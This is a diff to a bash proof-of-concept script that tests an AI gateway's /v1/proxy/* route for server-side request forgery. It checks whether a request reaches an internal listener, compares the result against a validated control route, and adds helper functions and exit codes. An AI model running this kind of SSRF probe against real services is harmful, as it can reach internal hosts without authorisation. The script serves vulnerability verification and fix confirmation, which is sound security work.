@@ -16,9 +16,11 @@
 #   0  = VULNERABLE (proof confirmed: proxy route reaches internal host AND
 #                       listener recorded it; validated route blocks it AND
 #                       listener recorded nothing new)
-#   1  = NOT VULNERABLE (fix appears applied: both routes block private host)
+#   1  = NOT VULNERABLE (fix appears applied: both routes block private host
+#                       AND listener records neither request)
 #   2  = PREFLIGHT FAILURE (gateway not reachable, listener not reachable,
 #                           missing dependencies, etc.)
+#   3  = INCONCLUSIVE (results do not match any expected pattern)
 #
 # Usage:
 #   GATEWAY=http://127.0.0.1:8787 \
@@ -68,9 +70,58 @@ http_once() {
   local body="$1"; shift
   local tmp
   tmp="$(mktemp)"
-  HTTP_ONCE_STATUS=$(curl -s -m 15 -o "$tmp" -w '%{http_code}' -X "$method" "$url" -d "$body" "$@" 2>/dev/null || echo "000")
+  local rc=0
+  local raw_status
+  raw_status=$(curl -s -m 15 -o "$tmp" -w '%{http_code}' -X "$method" "$url" -d "$body" "$@" 2>/dev/null) || rc=$?
+  # Normalize: curl can already emit '000' on failure; avoid double '000000'
+  if [ "$rc" -ne 0 ] || [ -z "$raw_status" ]; then
+    HTTP_ONCE_STATUS="000"
+  else
+    HTTP_ONCE_STATUS="$raw_status"
+  fi
   HTTP_ONCE_BODY="$(cat "$tmp" 2>/dev/null || echo "")"
   rm -f "$tmp"
+}
+
+# Perform a single HTTP status-only check (preflight).
+# Usage: http_status_once <url>
+# Sets global: HTTP_STATUS_CODE
+http_status_once() {
+  local url="$1"
+  local tmp
+  tmp="$(mktemp)"
+  local rc=0
+  local raw_status
+  raw_status=$(curl -s -m 5 -o "$tmp" -w '%{http_code}' "$url" 2>/dev/null) || rc=$?
+  if [ "$rc" -ne 0 ] || [ -z "$raw_status" ]; then
+    HTTP_STATUS_CODE="000"
+  else
+    HTTP_STATUS_CODE="$raw_status"
+  fi
+  rm -f "$tmp"
+}
+
+# Check if the listener hit file contains a request with the given unique ID.
+# Sets global: LISTENER_HIT (0 or 1)
+check_listener_hit() {
+  local expected_id="$1"
+  LISTENER_HIT=0
+  if [ -f "$HIT" ]; then
+    if python3 -c "
+import json, sys
+try:
+    data = json.load(open('$HIT'))
+    body = data.get('body', '')
+    if '${expected_id}' in body:
+        sys.exit(0)
+    else:
+        sys.exit(1)
+except Exception:
+    sys.exit(1)
+" 2>/dev/null; then
+      LISTENER_HIT=1
+    fi
+  fi
 }
 
 ###############################################################################
@@ -81,22 +132,22 @@ check_dependency curl
 check_dependency python3
 
 # Gateway reachable?
-GW_CODE=$(curl -s -m 5 -o /dev/null -w '%{http_code}' "${GATEWAY}/" 2>/dev/null || echo "000")
-if [ "$GW_CODE" = "000" ]; then
+http_status_once "${GATEWAY}/"
+if [ "$HTTP_STATUS_CODE" = "000" ]; then
   err "gateway not reachable at ${GATEWAY}"
   err "  start with: npx tsx src/start-server.ts --port=8787 --headless"
   exit 2
 fi
-log "gateway reachable at ${GATEWAY} (HTTP ${GW_CODE})"
+log "gateway reachable at ${GATEWAY} (HTTP ${HTTP_STATUS_CODE})"
 
 # Listener reachable on private address?
-LISTENER_CODE=$(curl -s -m 5 -o /dev/null -w '%{http_code}' "http://${INTERNAL_IP}:${PORT}/" 2>/dev/null || echo "000")
-if [ "$LISTENER_CODE" = "000" ]; then
+http_status_once "http://${INTERNAL_IP}:${PORT}/"
+if [ "$HTTP_STATUS_CODE" = "000" ]; then
   err "listener not reachable at http://${INTERNAL_IP}:${PORT}/"
   err "  start: python3 pocs/internal_listener.py ${INTERNAL_IP} ${PORT} ${HIT}"
   exit 2
 fi
-log "listener reachable at http://${INTERNAL_IP}:${PORT}/ (HTTP ${LISTENER_CODE})"
+log "listener reachable at http://${INTERNAL_IP}:${PORT}/ (HTTP ${HTTP_STATUS_CODE})"
 
 # Reset the hit file so we start clean
 rm -f "$HIT"
@@ -107,7 +158,6 @@ rm -f "$HIT"
 ###############################################################################
 log "Test 1: vulnerable route POST /v1/proxy/* (no requestValidator)"
 
-# Send the request exactly once, capturing status and body together
 http_once POST "$VULN_ROUTE" "$PAYLOAD_VULN" \
   -H 'content-type: application/json' \
   -H 'x-portkey-provider: openai' \
@@ -119,31 +169,15 @@ VULN_BODY="${HTTP_ONCE_BODY}"
 log "  vulnerable route HTTP: ${VULN_CODE}"
 log "  vulnerable route body: ${VULN_BODY}"
 
-# Give the listener a moment to write the hit file
 sleep 1
 
-# Did the listener record a request matching our unique ID?
-VULN_LISTENER_HIT=0
-if [ -f "$HIT" ]; then
-  if python3 -c "
-import json, sys
-try:
-    data = json.load(open('$HIT'))
-    body = data.get('body', '')
-    if '${VULN_ID}' in body:
-        sys.exit(0)
-    else:
-        sys.exit(1)
-except Exception:
-    sys.exit(1)
-" 2>/dev/null; then
-    VULN_LISTENER_HIT=1
-    log "  listener recorded request with ID '${VULN_ID}' — SSRF CONFIRMED at listener level"
-  else
-    log "  listener hit file exists but does not contain request ID '${VULN_ID}'"
-  fi
+check_listener_hit "$VULN_ID"
+VULN_LISTENER_HIT="${LISTENER_HIT}"
+
+if [ "$VULN_LISTENER_HIT" = "1" ]; then
+  log "  listener recorded request with ID '${VULN_ID}' — SSRF CONFIRMED at listener level"
 else
-  log "  listener recorded nothing (no hit file)"
+  log "  listener recorded nothing matching request ID '${VULN_ID}'"
 fi
 
 ###############################################################################
@@ -164,26 +198,13 @@ log "  control route body: ${CTRL_BODY}"
 
 sleep 1
 
-# Did the listener record a second request (the control test)?
-CTRL_LISTENER_HIT=0
-if [ -f "$HIT" ]; then
-  if python3 -c "
-import json, sys
-try:
-    data = json.load(open('$HIT'))
-    body = data.get('body', '')
-    if '${CTRL_ID}' in body:
-        sys.exit(0)
-    else:
-        sys.exit(1)
-except Exception:
-    sys.exit(1)
-" 2>/dev/null; then
-    CTRL_LISTENER_HIT=1
-    log "  WARNING: listener recorded control request with ID '${CTRL_ID}' — validator may be bypassed"
-  else
-    log "  listener did not record control request ID '${CTRL_ID}' — validator working at listener level"
-  fi
+check_listener_hit "$CTRL_ID"
+CTRL_LISTENER_HIT="${LISTENER_HIT}"
+
+if [ "$CTRL_LISTENER_HIT" = "1" ]; then
+  log "  WARNING: listener recorded control request with ID '${CTRL_ID}' — validator may be bypassed"
+else
+  log "  listener did not record control request ID '${CTRL_ID}' — validator working at listener level"
 fi
 
 ###############################################################################
@@ -201,14 +222,16 @@ if [ "$VULN_CODE" = "200" ] && [ "$VULN_LISTENER_HIT" = "1" ] \
   echo "  - /v1/* returns HTTP 400 AND listener recorded nothing — validator working"
   echo "  - Fix: add requestValidator to /v1/proxy/*"
   exit 0
-elif [ "$VULN_CODE" = "400" ] && [ "$CTRL_CODE" = "400" ]; then
+elif [ "$VULN_CODE" = "400" ] && [ "$CTRL_CODE" = "400" ] \
+     && [ "$VULN_LISTENER_HIT" = "0" ] && [ "$CTRL_LISTENER_HIT" = "0" ]; then
   echo "STATUS: NOT VULNERABLE (fix appears applied)"
   echo "  - Both routes block private host (HTTP 400)"
+  echo "  - Listener recorded neither request — validator confirmed at listener level"
   echo "  - /v1/proxy/* now has requestValidator"
   exit 1
 else
   echo "STATUS: INCONCLUSIVE"
   echo "  - vulnerable route:       HTTP ${VULN_CODE}, listener hit: ${VULN_LISTENER_HIT}"
   echo "  - control route:          HTTP ${CTRL_CODE}, listener hit: ${CTRL_LISTENER_HIT}"
-  exit 2
+  exit 3
 fi
